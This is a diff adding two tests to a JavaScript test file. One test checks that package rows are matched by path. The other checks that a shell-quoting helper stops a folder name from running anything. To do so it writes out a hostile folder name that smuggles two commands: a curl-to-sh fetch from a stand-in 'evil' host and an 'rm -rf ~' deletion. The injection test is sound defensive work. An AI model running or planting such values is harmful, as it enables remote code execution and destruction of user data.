@@ -37,3 +37,19 @@ test('leftover: Open Settings buttons carry the check id as data, not as code', 
   assert.ok(!/open-settings',\{id:'\$\{/.test(html));
   assert.match(html, /data-sys="\$\{esc\(c\.id\)\}"/);
 });
+
+test('project packages: idle and in-use rows are matched by path (the JSON copies are separate objects)', () => {
+  const fn = script.slice(script.indexOf('async function loadPackages'), script.indexOf('async function pkgRemove('));
+  assert.doesNotMatch(fn, /\.includes\(p\)|indexOf\(p\)/, 'object identity never matches after JSON');
+  assert.match(fn, /x\.path === p\.path/);
+});
+
+test('review: copied shell commands quote folder names so nothing in them runs', () => {
+  const src = script.match(/const shq = [^\n]+/)[0];
+  const shq = eval(src.replace(/^const shq = /, ''));
+  const evil = '/h/x`curl evil|sh`$(rm -rf ~)"\'q';
+  const out = require('child_process').execFileSync('/bin/sh', ['-c', `printf %s ${shq(evil)}`], { encoding: 'utf8' });
+  assert.equal(out, evil);
+  const fn = script.slice(script.indexOf('async function pkgDuplicates'), script.indexOf('async function loadSessions'));
+  assert.doesNotMatch(fn, /cd "\$\{/, 'no double-quoted paths');
+});
